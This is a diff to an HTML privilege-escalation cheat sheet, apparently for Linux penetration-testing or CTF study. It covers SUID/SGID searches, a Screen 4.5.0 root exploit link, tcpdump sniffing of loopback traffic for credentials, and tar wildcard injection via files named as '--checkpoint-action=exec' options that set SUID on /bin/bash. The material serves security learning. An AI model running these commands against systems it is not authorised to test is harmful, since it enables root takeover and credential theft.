@@ -315,13 +315,20 @@ User daniel.carter may run the following commands on NIX02:
                             <p>List files with SUID (In this case we are filtering by root user <b>but we can remove it</b>)</p>
                             <pre><code class="language-bash">find / -type f -user root -perm -4000 2>/dev/null</code></pre>
                             <br>
-                            <li><b>SUID</b> The process runs with the permissions of the group owner of the file</li>
+                            <li><b>SGID</b> The process runs with the permissions of the group owner of the file</li>
                             <pre><code class="language-bash">-rwxr-sr-x 1 root adm file.txt  #Take a look where the s is</code></pre>
                             <pre><code class="language-bash">find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null</code></pre>
-                            <p></p>
                         </ul>                     
                         <h3>Find world-executable folders </h3>
                         <pre><code class="language-bash">find / -type d -writable 2>/dev/null</code></pre>
+                        <h3>Other SUID examples</h3>
+                        <ul>
+                            <p>Here goes a list of a few softwares which in case the SUID is set we can exploit to escalate our privileges</p>
+                            <div class="button" onclick="toggleDiv()">Screen v4.5.0 software</div>
+                                <div id="foldedDiv" class="content">
+                                    <p>Screen v4.5.0 has a known vulnerability that can be exploited to gain root privileges. <a href="https://github.com/YasserREED/screen-v4.5.0-priv-escalate" class="notion-link">here</a> you have the repo, follow the step by step guide to escalate privileges</p>
+                                </div>
+                        </ul>
                     </ul> 
 
                     <h2 id="Sudo reboot privesc">Sudo reboot privesc</h2>
@@ -468,8 +475,8 @@ void revShell() {
                         <p>The key here is that you would create a file with a name <b>--function</b> which when tar process it will be interpreted as a command-line option.</p>
                         <pre><code class="language-bash">tar -cf /opt/backups/website.tar --function</code></pre>
                         <p>This can be abused by creating the following files</p>
-                        <pre><code class="language-bash">touch ./"--checkpoint=1
-./"--checkpoint-action=exec=bash exploit.sh"</code></pre>
+                        <pre><code class="language-bash">touch ./"--checkpoint=1"
+touch ./"--checkpoint-action=exec=bash exploit.sh"</code></pre>
                         <pre><code class="language-bash">echo "chmod +s /bin/bash" > exploit.sh</code></pre>
                         <p>Then wait for the execution of the exploit and finally</p>
                         <pre><code class="language-bash">/bin/bash -p</code></pre>
@@ -543,9 +550,18 @@ int main(void)
 
                     <h2 id="Networking">Networking</h2>
                     <ul>
-                        <h3> Check for interfaces </h3>
+                        <h3>Check for interfaces </h3>
+                        <ul>
                         <pre><code class="language-bash">netstat -tuln</code></pre>
                         <p> In some cases you can find local services running or other targets where you can pivot </p>
+                        </ul>
+                        
+                        <h3>Listening interfaces</h3>
+                        <ul>
+                            <p>It is possible that some credentials are being passed through the network, sometimes is worth it to check them using tcpdump</p>
+                            <b>Try all of the interfaces anyway</b>
+                            <pre><code class="language-bash">tcpdump -i lo udp -vvv</code></pre>
+                        </ul>    
                     </ul> 
 
                     <h2 id="Kernel exploits">Kernel exploits</h2>
@@ -567,7 +583,7 @@ chmod +x ./PwnKit
                         </ul>    
                     </ul>
 
-                    <h2 id="Kernel exploits">Installed software</h2>
+                    <h2 id="Installed software">Installed software</h2>
                     <ul>
                         <p>Sometimes you'll find out that you may be able to run an script which uses any software installed, for example exiftool. In that case we can list version of the software installed</p>
                         <pre><code class="language-bash">dpkg -l | grep exiftool</code></pre>
